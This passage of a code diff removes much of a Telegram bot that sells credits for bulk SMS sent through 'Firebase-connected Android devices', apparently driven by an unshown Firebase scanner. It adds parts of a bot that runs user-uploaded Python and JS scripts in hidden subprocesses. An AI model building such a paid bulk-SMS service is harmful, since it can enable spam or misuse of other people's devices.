-        credits = int(msg.text.strip())
-        await state.update_data(plan_credits=credits)
-    except:
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Valid number bhejo.", parse_mode="HTML")
-        return
-    await state.set_state(S.add_plan_link)
-    await msg.answer(
-        f"{em(EMOJI_MONEY, '💳')} <b>{sc('step 4/4')}</b>\n\nPayment redirect link bhejo:\n"
-        f"<i>Example: {SUPER_ADMIN_LINK} ya koi payment URL</i>",
-        reply_markup=kb([(f"{sc('cancel')}", "owner:pricing:menu")]),
-        parse_mode="HTML"
-    )
-
-@dp.message(StateFilter(S.add_plan_link))
-async def owner_pricing_link(msg: Message, state: FSMContext):
-    d = load()
-    if not is_owner(msg.from_user.id, d):
-        await state.clear()
-        return
-    link = msg.text.strip()
-    if not link.startswith("http"):
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Valid URL bhejo (https:// se start hona chahiye).", parse_mode="HTML")
-        return
-
-    fsmd = await state.get_data()
-    plan = {
-        "id": str(int(time.time())),
-        "name": fsmd.get("plan_name", "Plan"),
-        "price": fsmd.get("plan_price", 0),
-        "credits": fsmd.get("plan_credits", 0),
-        "currency": "INR",
-        "payment_link": link
-    }
-    d.setdefault("pricing", {}).setdefault("plans", []).append(plan)
-    save(d)
-    await state.clear()
-    await msg.answer(
-        f"{em(EMOJI_CHECK, '✅')} <b>Plan Added!</b>\n\n{em(EMOJI_STAR, '📋')} {plan['name']}\n{em(EMOJI_MONEY, '💰')} {plan['price']} INR = {plan['credits']} credits\n{em(EMOJI_GEAR, '🔗')} {plan['payment_link']}",
-        reply_markup=kb([(f"{sc('back')}", "owner:pricing:menu")]),
-        parse_mode="HTML"
-    )
-
-@dp.callback_query(F.data == "owner:pricing:remove")
-async def owner_pricing_remove(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner Only!", show_alert=True)
-        return
-    plans = d.get("pricing", {}).get("plans", [])
-    if not plans:
-        await cq.answer("❌ Koi plan nahi hai!", show_alert=True)
-        return
-
-    rows = []
-    for plan in plans:
-        rows.append([btn(f"{plan['name'][:25]}", f"owner:pricing:del:{plan['id']}", EMOJI_CROSS, "🗑")])
-    rows.append([btn("ʙᴀᴄᴋ", "owner:pricing:menu", EMOJI_GEAR, "🔙")])
-
-    await cq.message.edit_text(
-        f"{em(EMOJI_CROSS, '🗑')} <b>Remove Plan</b>\n\nKaunsa plan hataana hai?",
-        reply_markup=InlineKeyboardMarkup(inline_keyboard=rows),
-        parse_mode="HTML"
-    )
-
-@dp.callback_query(F.data.startswith("owner:pricing:del:"))
-async def owner_pricing_del(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner Only!", show_alert=True)
-        return
-    plan_id = cq.data.split("owner:pricing:del:", 1)[1]
-    plans = d.get("pricing", {}).get("plans", [])
-    d["pricing"]["plans"] = [p for p in plans if p["id"] != plan_id]
-    save(d)
-    await cq.answer("🗑 Plan removed!")
-    await owner_pricing_menu(cq, state)
-
-@dp.callback_query(F.data == "owner:redeem:menu")
-async def owner_redeem_menu(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner Only!", show_alert=True)
-        return
-    codes = d.get("redeem_codes", {})
-
-    text = f"{em(EMOJI_GIFT, '🎁')} <b>Redeem Codes</b>\n\nTotal: <b>{len(codes)}</b>\n\n"
-    for code, data in list(codes.items())[:10]:
-        status = f"{em(EMOJI_CHECK, '✅')} Active" if data.get("uses_left", 0) > 0 else f"{em(EMOJI_CROSS, '❌')} Expired"
-        text += f"<code>{code}</code> — {em(EMOJI_MONEY, '💰')}{data['credits']} — {status} ({data.get('uses_left', 0)} left)\n"
-
-    rows = [
-        [btn("ɢᴇɴᴇʀᴀᴛᴇ ᴄᴏᴅᴇ", "owner:redeem:gen", EMOJI_CHECK, "➕")],
-        [btn("ᴅᴇʟᴇᴛᴇ ᴄᴏᴅᴇ", "owner:redeem:del", EMOJI_CROSS, "🗑")],
-        [btn("ʙᴀᴄᴋ", "owner:home", EMOJI_GEAR, "🔙")]
-    ]
-    await cq.message.edit_text(text, reply_markup=InlineKeyboardMarkup(inline_keyboard=rows), parse_mode="HTML")
-
-@dp.callback_query(F.data == "owner:redeem:gen")
-async def owner_redeem_gen_start(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner Only!", show_alert=True)
-        return
-    await state.set_state(S.gen_redeem_credits)
-    await cq.message.edit_text(
-        f"{em(EMOJI_GIFT, '🎁')} <b>Generate Redeem Code</b>\n\n{sc('step 1/2')}: Kitne credits dena hai?\n<i>Example: 50</i>",
-        reply_markup=kb([(f"{sc('cancel')}", "owner:redeem:menu")]),
-        parse_mode="HTML"
-    )
-
-@dp.message(StateFilter(S.gen_redeem_credits))
-async def owner_redeem_credits(msg: Message, state: FSMContext):
-    if not is_owner(msg.from_user.id, load()):
-        await state.clear()
-        return
-    try:
-        credits = int(msg.text.strip())
-        await state.update_data(gen_credits=credits)
-    except:
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Valid number bhejo.", parse_mode="HTML")
-        return
-    await state.set_state(S.gen_redeem_uses)
-    await msg.answer(
-        f"{em(EMOJI_GIFT, '🎁')} <b>{sc('step 2/2')}</b>\n\nKitni baar use ho sakta hai?\n<i>Example: 10</i>",
-        reply_markup=kb([(f"{sc('cancel')}", "owner:redeem:menu")]),
-        parse_mode="HTML"
-    )
-
-@dp.message(StateFilter(S.gen_redeem_uses))
-async def owner_redeem_uses(msg: Message, state: FSMContext):
-    d = load()
-    if not is_owner(msg.from_user.id, d):
-        await state.clear()
-        return
-    try:
-        uses = int(msg.text.strip())
-        if uses < 1: raise ValueError
-    except:
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Valid number bhejo (1 ya zyada).", parse_mode="HTML")
-        return
-
-    fsmd = await state.get_data()
-    credits = fsmd.get("gen_credits", 10)
-
-    while True:
-        code = "GIFT" + "".join(random.choices(string.ascii_uppercase + string.digits, k=8))
-        if code not in d.get("redeem_codes", {}):
-            break
-
-    d.setdefault("redeem_codes", {})[code] = {
-        "credits": credits,
-        "uses_left": uses,
-        "created_by": msg.from_user.id,
-        "created_at": int(time.time()),
-        "used_by": []
-    }
-    save(d)
-    await state.clear()
-    await msg.answer(
-        f"{em(EMOJI_GIFT, '🎉')} <b>Redeem Code Generated!</b>\n\n"
-        f"{em(EMOJI_GIFT, '🎁')} Code: <code>{code}</code>\n"
-        f"{em(EMOJI_MONEY, '💰')} Credits: <b>{credits}</b>\n"
-        f"{em(EMOJI_STAR, '🔢')} Max Uses: <b>{uses}</b>\n\n"
-        f"<i>Users is code se redeem karke credits le sakte hain.</i>",
-        reply_markup=kb([(f"{sc('back')}", "owner:redeem:menu")]),
-        parse_mode="HTML"
-    )
-
-@dp.callback_query(F.data == "owner:redeem:del")
-async def owner_redeem_del_menu(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner Only!", show_alert=True)
-        return
-    codes = d.get("redeem_codes", {})
-    if not codes:
-        await cq.answer("❌ Koi code nahi hai!", show_alert=True)
-        return
-
-    rows = []
-    for code in list(codes.keys())[:20]:
-        rows.append([btn(code, f"owner:redeem:deldo:{code}", EMOJI_CROSS, "🗑")])
-    rows.append([btn("ʙᴀᴄᴋ", "owner:redeem:menu", EMOJI_GEAR, "🔙")])
-
-    await cq.message.edit_text(
-        f"{em(EMOJI_CROSS, '🗑')} <b>Delete Redeem Code</b>",
-        reply_markup=InlineKeyboardMarkup(inline_keyboard=rows),
-        parse_mode="HTML"
-    )
-
-@dp.callback_query(F.data.startswith("owner:redeem:deldo:"))
-async def owner_redeem_del_do(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner Only!", show_alert=True)
-        return
-    code = cq.data.split("owner:redeem:deldo:", 1)[1]
-    if code in d.get("redeem_codes", {}):
-        del d["redeem_codes"][code]
-        save(d)
-    await cq.answer("🗑 Code deleted!")
-    await owner_redeem_menu(cq, state)
-
-@dp.callback_query(F.data == "owner:credits:add")
-async def owner_credits_add_start(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner Only!", show_alert=True)
-        return
-    await state.set_state(S.add_credits_uid)
-    await cq.message.edit_text(
-        f"{em(EMOJI_MONEY, '💰')} <b>Add Credits</b>\n\n{sc('step 1/2')}: User ka Telegram ID bhejo:",
-        reply_markup=kb([(f"{sc('cancel')}", "owner:home")]),
-        parse_mode="HTML"
-    )
-
-@dp.message(StateFilter(S.add_credits_uid))
-async def owner_credits_add_uid(msg: Message, state: FSMContext):
-    if not is_owner(msg.from_user.id, load()):
-        await state.clear()
-        return
-    try:
-        uid = int(msg.text.strip())
-        await state.update_data(credit_uid=uid)
-    except:
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Valid ID bhejo.", parse_mode="HTML")
-        return
-    await state.set_state(S.add_credits_amount)
-    await msg.answer(
-        f"{em(EMOJI_MONEY, '💰')} <b>{sc('step 2/2')}</b>\n\nKitne credits add karne hain?",
-        reply_markup=kb([(f"{sc('cancel')}", "owner:home")]),
-        parse_mode="HTML"
-    )
-
-@dp.message(StateFilter(S.add_credits_amount))
-async def owner_credits_add_amount(msg: Message, state: FSMContext):
-    d = load()
-    if not is_owner(msg.from_user.id, d):
-        await state.clear()
-        return
-    try:
-        amount = int(msg.text.strip())
-    except:
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Valid number bhejo.", parse_mode="HTML")
-        return
-
-    fsmd = await state.get_data()
-    uid = fsmd.get("credit_uid")
-    add_credits(uid, amount, d, is_manual=True)
-    save(d)
-    await state.clear()
-
-    try:
-        await msg.bot.send_message(
-            uid,
-            f"{em(EMOJI_MONEY, '💰')} <b>Credits Added!</b>\n\n+{amount} credits mile hain!\n{em(EMOJI_MONEY, '💳')} Balance: <b>{get_user_credits(uid, d)}</b>",
-            parse_mode="HTML"
-        )
-    except: pass
-
-    await msg.answer(
-        f"{em(EMOJI_CHECK, '✅')} <b>{amount} credits</b> added to <code>{uid}</code>!\n{em(EMOJI_MONEY, '💳')} New Balance: <b>{get_user_credits(uid, d)}</b>",
-        reply_markup=kb([(f"{sc('back')}", "owner:home")]),
-        parse_mode="HTML"
-    )
-
-@dp.callback_query(F.data == "owner:credits:deduct")
-async def owner_credits_deduct_start(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner Only!", show_alert=True)
-        return
-    await state.set_state(S.deduct_credits_uid)
-    await cq.message.edit_text(
-        f"{em(EMOJI_MONEY, '💰')} <b>Deduct Credits</b>\n\n{sc('step 1/2')}: User ka Telegram ID bhejo:",
-        reply_markup=kb([(f"{sc('cancel')}", "owner:home")]),
-        parse_mode="HTML"
-    )
-
-@dp.message(StateFilter(S.deduct_credits_uid))
-async def owner_credits_deduct_uid(msg: Message, state: FSMContext):
-    if not is_owner(msg.from_user.id, load()):
-        await state.clear()
-        return
-    try:
-        uid = int(msg.text.strip())
-        await state.update_data(deduct_uid=uid)
-    except:
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Valid ID bhejo.", parse_mode="HTML")
-        return
-    await state.set_state(S.deduct_credits_amount)
-    await msg.answer(
-        f"{em(EMOJI_MONEY, '💰')} <b>{sc('step 2/2')}</b>\n\nKitne credits deduct karne hain?",
-        reply_markup=kb([(f"{sc('cancel')}", "owner:home")]),
-        parse_mode="HTML"
-    )
-
-@dp.message(StateFilter(S.deduct_credits_amount))
-async def owner_credits_deduct_amount(msg: Message, state: FSMContext):
-    d = load()
-    if not is_owner(msg.from_user.id, d):
-        await state.clear()
-        return
-    try:
-        amount = int(msg.text.strip())
-    except:
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Valid number bhejo.", parse_mode="HTML")
-        return
-
-    fsmd = await state.get_data()
-    uid = fsmd.get("deduct_uid")
-    success = deduct_credits(uid, amount, d)
-    save(d)
-    await state.clear()
-
-    if success:
+        logger.info(f"Starting long-running Python process for {script_key}")
+        log_file_path = os.path.join(user_folder, f"{os.path.splitext(file_name)[0]}.log")
+        log_file = None; process = None
+        try: log_file = open(log_file_path, 'w', encoding='utf-8', errors='ignore')
+        except Exception as e:
+             logger.error(f"Failed to open log file '{log_file_path}' for {script_key}: {e}", exc_info=True)
+             bot.reply_to(message_obj_for_reply, f"❌ Failed to open log file '{log_file_path}': {e}")
+             return
         try:
-            await msg.bot.send_message(
-                uid,
-                f"{em(EMOJI_WARNING, '⚠️')} <b>Credits Deducted!</b>\n\n-{amount} credits kat gaye.\n{em(EMOJI_MONEY, '💳')} Balance: <b>{get_user_credits(uid, d)}</b>",
-                parse_mode="HTML"
+            startupinfo = None; creationflags = 0
+            if os.name == 'nt':
+                 startupinfo = subprocess.STARTUPINFO(); startupinfo.dwFlags |= subprocess.STARTF_USESHOWWINDOW
+                 startupinfo.wShowWindow = subprocess.SW_HIDE
+            process = subprocess.Popen(
+                [sys.executable, script_path], cwd=user_folder, stdout=log_file, stderr=log_file,
+                stdin=subprocess.PIPE, startupinfo=startupinfo, creationflags=creationflags,
+                encoding='utf-8', errors='ignore'
             )
-        except: pass
-        await msg.answer(
-            f"{em(EMOJI_CHECK, '✅')} <b>{amount} credits</b> deducted from <code>{uid}</code>!\n{em(EMOJI_MONEY, '💳')} New Balance: <b>{get_user_credits(uid, d)}</b>",
-            reply_markup=kb([(f"{sc('back')}", "owner:home")]),
-            parse_mode="HTML"
-        )
-    else:
-        await msg.answer(
-            f"{em(EMOJI_CROSS, '❌')} Insufficient credits! User ke paas sirf <b>{get_user_credits(uid, d)}</b> credits hain.",
-            reply_markup=kb([(f"{sc('back')}", "owner:home")]),
-            parse_mode="HTML"
-        )
-
-@dp.callback_query(F.data == "owner:settings")
-async def owner_settings(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner Only!", show_alert=True)
-        return
-    settings = d.get("settings", {})
-
-    text = (
-        f"{em(EMOJI_GEAR, '⚙️')} <b>Bot Settings</b>\n\n"
-        f"{em(EMOJI_GIFT, '🎁')} Referral Credits: <b>{settings.get('ref_credits', 3)}</b>\n"
-        f"{em(EMOJI_CROWN, '👑')} Max Owners: <b>{settings.get('max_owners', 6)}</b>\n\n"
-        f"<i>Settings change karne ke liye niche se select karein.</i>"
-    )
-    rows = [
-        [btn("sᴇᴛ ʀᴇғᴇʀʀᴀʟ ᴄʀᴇᴅɪᴛs", "owner:settings:ref", EMOJI_GIFT, "🎁")],
-        [btn("ʙᴀᴄᴋ", "owner:home", EMOJI_GEAR, "🔙")]
-    ]
-    await cq.message.edit_text(text, reply_markup=InlineKeyboardMarkup(inline_keyboard=rows), parse_mode="HTML")
-
-@dp.callback_query(F.data == "owner:settings:ref")
-async def owner_settings_ref(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner Only!", show_alert=True)
-        return
-    await state.set_state(S.set_ref_credits)
-    await cq.message.edit_text(
-        f"{em(EMOJI_GIFT, '🎁')} <b>Set Referral Credits</b>\n\nReferral pe kitne credits dena hai?\n<i>Example: 5</i>",
-        reply_markup=kb([(f"{sc('cancel')}", "owner:settings")]),
-        parse_mode="HTML"
-    )
-
-@dp.message(StateFilter(S.set_ref_credits))
-async def owner_settings_ref_done(msg: Message, state: FSMContext):
-    d = load()
-    if not is_owner(msg.from_user.id, d):
-        await state.clear()
-        return
-    try:
-        credits = int(msg.text.strip())
-        if credits < 0: raise ValueError
-    except:
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Valid positive number bhejo.", parse_mode="HTML")
-        return
-
-    d.setdefault("settings", {})["ref_credits"] = credits
-    d["premium"]["ref_credits"] = credits
-    save(d)
-    await state.clear()
-    await msg.answer(
-        f"{em(EMOJI_CHECK, '✅')} <b>Referral Credits Updated!</b>\n\nAb har referral pe <b>{credits}</b> credits milenge.",
-        reply_markup=kb([(f"{sc('back')}", "owner:settings")]),
-        parse_mode="HTML"
-    )
-
-@dp.callback_query(F.data == "owner:activity")
-async def owner_activity_log(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner Only!", show_alert=True)
-        return
-
-    log_entries = d.get("activity_log", [])[-20:]
-    if not log_entries:
-        text = f"{em(EMOJI_GEAR, '📜')} <b>Activity Log</b>\n\n<i>Koi activity nahi hai abhi tak.</i>"
-    else:
-        lines = [f"{em(EMOJI_GEAR, '📜')} <b>Recent Activity Log</b>\n"]
-        for entry in reversed(log_entries):
-            ts = fmt_time(entry.get("timestamp", 0))
-            action = entry.get("action", "unknown")
-            uid = entry.get("uid", 0)
-            details = entry.get("details", "")
-            lines.append(f"[{ts}] <code>{uid}</code> — <b>{action}</b> — {details}")
-        text = "\n".join(lines)
-
-    await cq.message.edit_text(
-        text,
-        reply_markup=kb([
-            (f"{sc('refresh')}", "owner:activity"),
-            (f"{sc('back')}", "owner:home")
-        ]),
-        parse_mode="HTML"
-    )
-
-@dp.callback_query(F.data == "owner:sms_history")
-async def owner_sms_history(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner Only!", show_alert=True)
-        return
-
-    all_history = d.get("sms_history", {})
-    total_entries = sum(len(v) for v in all_history.values())
-
-    text = f"{em(EMOJI_STAR, '📋')} <b>Global SMS History</b>\n\nTotal Records: <b>{total_entries}</b>\n\n"
-    text += "<i>Per-user history unke Stats mein available hai.</i>"
-
-    await cq.message.edit_text(
-        text,
-        reply_markup=kb([(f"{sc('back')}", "owner:home")]),
-        parse_mode="HTML"
-    )
-
-@dp.callback_query(F.data.in_(["user:home", "user:cancel"]))
-async def user_home(cq: CallbackQuery, state: FSMContext):
-    await state.clear()
-    d = load()
-    uid = cq.from_user.id
-
-    joined, missing = await user_joined_all(cq.bot, uid, d)
-    if not joined:
-        await cq.message.edit_text(force_join_text(missing), reply_markup=force_join_kb(missing), parse_mode="HTML", disable_web_page_preview=True)
-        return
-
-    if is_owner(uid, d):
-        await cq.message.edit_text(owner_panel_text(d), reply_markup=owner_kb(d), parse_mode="HTML")
-        return
-    if is_admin(uid, d):
-        await cq.message.edit_text(admin_panel_text(d), reply_markup=admin_kb(d), parse_mode="HTML")
-        return
-    if not can_use(uid, d):
-        await cq.message.edit_text(f"{em(EMOJI_CROSS, '⛔')} Access nahi hai!\nContact: {SUPER_ADMIN_NAME}", parse_mode="HTML")
-        return
-    await cq.message.edit_text(user_home_text(uid, d), reply_markup=user_kb(), parse_mode="HTML")
-
-@dp.callback_query(F.data == "user:credits")
-async def user_credits(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    uid = cq.from_user.id
-    credits = get_user_credits(uid, d)
-    await cq.answer(f"💰 Credits: {credits}\nOwner: {SUPER_ADMIN_NAME}", show_alert=True)
-
-@dp.callback_query(F.data == "user:redeem")
-async def user_redeem_start(cq: CallbackQuery, state: FSMContext):
-    await state.set_state(S.redeem_code)
-    await cq.message.edit_text(
-        f"{em(EMOJI_GIFT, '🎁')} <b>Redeem Code</b>\n\nApna redeem code enter karein:\n<i>Example: GIFTABC123</i>",
-        reply_markup=kb([(f"{sc('cancel')}", "user:home")]),
-        parse_mode="HTML"
-    )
-
-@dp.message(StateFilter(S.redeem_code))
-async def user_redeem_done(msg: Message, state: FSMContext):
-    d = load()
-    uid = msg.from_user.id
-    code = msg.text.strip().upper()
-    await state.clear()
-
-    codes = d.get("redeem_codes", {})
-    if code not in codes:
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Invalid redeem code!", reply_markup=kb([(f"{sc('home')}", "user:home")]), parse_mode="HTML")
-        return
-
-    code_data = codes[code]
-    if code_data.get("uses_left", 0) <= 0:
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Ye code expire ho gaya hai!", reply_markup=kb([(f"{sc('home')}", "user:home")]), parse_mode="HTML")
-        return
-
-    if uid in code_data.get("used_by", []):
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Aap pehle se ye code use kar chuke hain!", reply_markup=kb([(f"{sc('home')}", "user:home")]), parse_mode="HTML")
-        return
-
-    credits = code_data["credits"]
-    add_credits(uid, credits, d, is_manual=False)
-    code_data["uses_left"] = code_data.get("uses_left", 1) - 1
-    code_data.setdefault("used_by", []).append(uid)
-    save(d)
-
-    await msg.answer(
-        f"{em(EMOJI_GIFT, '🎉')} <b>Redeem Successful!</b>\n\n{em(EMOJI_MONEY, '💰')} +{credits} credits added!\n{em(EMOJI_MONEY, '💳')} Balance: <b>{get_user_credits(uid, d)}</b>",
-        reply_markup=kb([(f"{sc('home')}", "user:home")]),
-        parse_mode="HTML"
-    )
-
-@dp.callback_query(F.data == "user:refer")
-async def user_refer(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    uid = cq.from_user.id
-    code = generate_user_refer_code(uid, d)
-    save(d)
-    ref_credits = d.get("settings", {}).get("ref_credits", 3)
-
-    me = await cq.bot.get_me()
-    await cq.message.edit_text(
-        f"{em(EMOJI_STAR, '👥')} <b>Referral Program</b>\n\n"
-        f"Apna referral code share karein aur har successful referral pe <b>{ref_credits}</b> credits paayein!\n\n"
-        f"{em(EMOJI_GIFT, '🎁')} Your Code: <code>{code}</code>\n\n"
-        f"{em(EMOJI_GEAR, '🔗')} Share Link:\n"
-        f"https://t.me/{me.username}?start={code}",
-        reply_markup=kb([(f"{sc('back')}", "user:home")]),
-        parse_mode="HTML"
-    )
-
-@dp.callback_query(F.data == "user:stats")
-async def user_stats(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    uid = cq.from_user.id
-    udata = d["users"].get(str(uid), {})
-    stats = d.get("stats", {})
-
-    await cq.message.edit_text(
-        f"{em(EMOJI_STAR, '📊')} <b>Your Stats</b>\n\n"
-        f"{em(EMOJI_MONEY, '💰')} Credits: <b>{udata.get('credits', 0)}</b>\n"
-        f"{em(EMOJI_CHECK, '📤')} SMS Sent: <b>{udata.get('uses', 0)}</b>\n"
-        f"{em(EMOJI_GEAR, '📅')} Joined: <b>{fmt_time(udata.get('joined_at', 0))}</b>\n\n"
-        f"{em(EMOJI_STAR, '📈')} Bot Total Sent: <b>{stats.get('total_sent', 0)}</b>",
-        reply_markup=kb([(f"{sc('back')}", "user:home")]),
-        parse_mode="HTML"
-    )
-
-@dp.callback_query(F.data == "user:sms_history")
-async def user_sms_history(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    uid = cq.from_user.id
-    history = d.get("sms_history", {}).get(str(uid), [])[-10:]
-
-    if not history:
-        text = f"{em(EMOJI_GEAR, '📜')} <b>Your SMS History</b>\n\n<i>Abhi tak koi SMS send nahi kiya.</i>"
-    else:
-        lines = [f"{em(EMOJI_GEAR, '📜')} <b>Your SMS History</b> (Last 10)\n"]
-        for i, entry in enumerate(reversed(history), 1):
-            ts = fmt_time(entry.get("timestamp", 0))
-            num = entry.get("number", "Unknown")
-            msg_preview = entry.get("message", "")[:30]
-            status = entry.get("status", "unknown")
-            status_icon = em(EMOJI_CHECK, "✅") if status == "sent" else em(EMOJI_CROSS, "🛑") if status == "stopped" else em(EMOJI_WARNING, "⏳")
-            lines.append(f"{i}. [{ts}] {status_icon} <code>{mask_number(num)}</code> — {msg_preview}...")
-        text = "\n".join(lines)
-
-    await cq.message.edit_text(text, reply_markup=kb([(f"{sc('back')}", "user:home")]), parse_mode="HTML")
-
-@dp.callback_query(F.data == "user:pricing")
-async def user_pricing(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    plans = d.get("pricing", {}).get("plans", [])
-
-    if not plans:
-        await cq.answer("❌ Abhi koi plan available nahi!", show_alert=True)
-        return
-
-    text = f"{em(EMOJI_MONEY, '💰')} <b>Buy Credits</b>\n\n"
-    for plan in plans:
-        text += f"{em(EMOJI_STAR, '📋')} <b>{plan['name']}</b>\n"
-        text += f"   {em(EMOJI_MONEY, '💰')} Price: <b>{plan['price']} {plan.get('currency', 'INR')}</b>\n"
-        text += f"   {em(EMOJI_GIFT, '🎁')} Credits: <b>{plan['credits']}</b>\n\n"
-
-    rows = []
-    for plan in plans:
-        rows.append([btn_url(f"Buy {sc(plan['name'][:20])}", plan['payment_link'], EMOJI_MONEY, "💳")])
-    rows.append([btn("ʙᴀᴄᴋ", "user:home", EMOJI_GEAR, "🔙")])
-
-    await cq.message.edit_text(text, reply_markup=InlineKeyboardMarkup(inline_keyboard=rows), parse_mode="HTML")
-
-@dp.callback_query(F.data == "user:info")
-async def user_info(cq: CallbackQuery, state: FSMContext):
-    await cq.message.edit_text(
-        f"{em(EMOJI_GEAR, 'ℹ️')} <b>SMS Ansh Bot {_VERSION}</b>\n\n"
-        f"{em(EMOJI_GEAR, '🤖')} Bot for sending bulk SMS via Firebase-connected Android devices.\n\n"
-        f"{em(EMOJI_CROWN, '👤')} Developer: <a href='{SUPER_ADMIN_LINK}'>{SUPER_ADMIN_NAME}</a>\n"
-        f"{em(EMOJI_BELL, '💬')} Support: Contact owner ({SUPER_ADMIN_NAME}) for any issues.\n\n"
-        f"<i>Bot use karne ke liye credits chahiye. Referral se free credits paayein!</i>",
-        reply_markup=kb([(f"{sc('back')}", "user:home")]),
-        parse_mode="HTML",
-        disable_web_page_preview=True
-    )
-
-@dp.callback_query(F.data == "noop")
-async def noop(cq: CallbackQuery):
-    await cq.answer()
-
-# ========== MAIN ==========
-async def main():
-    bot = Bot(token=BOT_TOKEN)
-    me = await bot.get_me()
-    log.info(f"@{me.username} — SMS Ansh Bot {_VERSION} started!")
-
-    # Setup Background Tasks
-    scanner_task = asyncio.create_task(background_firebase_scanner(bot))
-    backup_task = asyncio.create_task(background_backup_sender(bot))
-
-    # Setup Shutdown Hook
-    loop = asyncio.get_running_loop()
-    
-    def handle_exit(signum, frame):
-        log.warning(f"Received exit signal {signum}. Dispatching emergency backup...")
-        asyncio.create_task(send_emergency_backup_sync(bot, reason=f"Signal {signum} / Server Shutdown"))
-    
-    for sig in (signal.SIGINT, signal.SIGTERM):
-        try:
-            loop.add_signal_handler(sig, lambda s=sig: asyncio.create_task(send_emergency_backup_sync(bot, reason=f"Signal {s} / Server Shutdown")))
-        except NotImplementedError:
-            signal.signal(sig, handle_exit)
-
-    try:
-        await bot.send_message(
-            MAIN_OWNER,
-            f"{em(EMOJI_ROCKET, '🚀')} <b>SMS Ansh Bot {_VERSION} Online!</b>\n@{me.username}\n"
-            f"<code>{datetime.now().strftime('%Y-%m-%d %H:%M:%S')}</code>\n\n"
-            f"📦 <b>Emergency Shutdown Backup:</b> ENABLED (Auto-Rescue)\n"
-            f"🔄 <b>Hourly User Auto-Backup:</b> Active -> Logs Channel\n"
-            f"📥 <b>JSON Import / Export:</b> Active\n"
-            f"{em(EMOJI_STAR, '👥')} <b>Per-User Sessions:</b> 1000+ Concurrent Ready\n"
-            f"👤 <b>Bot Owner:</b> {SUPER_ADMIN_NAME}",
-            parse_mode="HTML"
-        )
+            logger.info(f"Started Python process {process.pid} for {script_key}")
+            bot_scripts[script_key] = {
+                'process': process, 'log_file': log_file, 'file_name': file_name,
+                'chat_id': message_obj_for_reply.chat.id, # Chat ID for potential future direct replies from script, defaults to admin/triggering user
+                'script_owner_id': script_owner_id, # Actual owner of the script
+                'start_time': datetime.now(), 'user_folder': user_folder, 'type': 'py', 'script_key': script_key
+            }
+            bot.reply_to(message_obj_for_reply, f"✅ Python script '{file_name}' started! (PID: {process.pid}) (For User: {script_owner_id})")
+        except FileNotFoundError:
+             logger.error(f"Python interpreter {sys.executable} not found for long run {script_key}")
+             bot.reply_to(message_obj_for_reply, f"❌ Error: Python interpreter '{sys.executable}' not found.")
+             if log_file and not log_file.closed: log_file.close()
+             if script_key in bot_scripts: del bot_scripts[script_key]
+        except Exception as e:
+            if log_file and not log_file.closed: log_file.close()
+            error_msg = f"❌ Error starting Python script '{file_name}': {str(e)}"
+            logger.error(error_msg, exc_info=True)
+            bot.reply_to(message_obj_for_reply, error_msg)
+            if process and process.poll() is None:
+                 logger.warning(f"Killing potentially started Python process {process.pid} for {script_key}")
+                 kill_process_tree({'process': process, 'log_file': log_file, 'script_key': script_key})
+            if script_key in bot_scripts: del bot_scripts[script_key]
     except Exception as e:
-        log.warning(f"Owner notify: {e}")
+        error_msg = f"❌ Unexpected error running Python script '{file_name}': {str(e)}"
+        logger.error(error_msg, exc_info=True)
+        bot.reply_to(message_obj_for_reply, error_msg)
+        if script_key in bot_scripts:
+             logger.warning(f"Cleaning up {script_key} due to error in run_script.")
+             kill_process_tree(bot_scripts[script_key])
+             del bot_scripts[script_key]
+
+def run_js_script(script_path, script_owner_id, user_folder, file_name, message_obj_for_reply, attempt=1):
+    """Run JS script. script_owner_id is used for the script_key. message_obj_for_reply is for sending feedback."""
+    max_attempts = 2
+    if attempt > max_attempts:
+        bot.reply_to(message_obj_for_reply, f"❌ Failed to run '{file_name}' after {max_attempts} attempts. Check logs.")
+        return
+
+    script_key = f"{script_owner_id}_{file_name}"
+    logger.info(f"Attempt {attempt} to run JS script: {script_path} (Key: {script_key}) for user {script_owner_id}")
 
     try:
-        await dp.start_polling(bot, allowed_updates=dp.resolve_used_update_types())
-    finally:
-        await send_emergency_backup_sync(bot, reason="Bot Polling Stopped / Shutdown")
-        await bot.session.close()
+        if not os.path.exists(script_path):
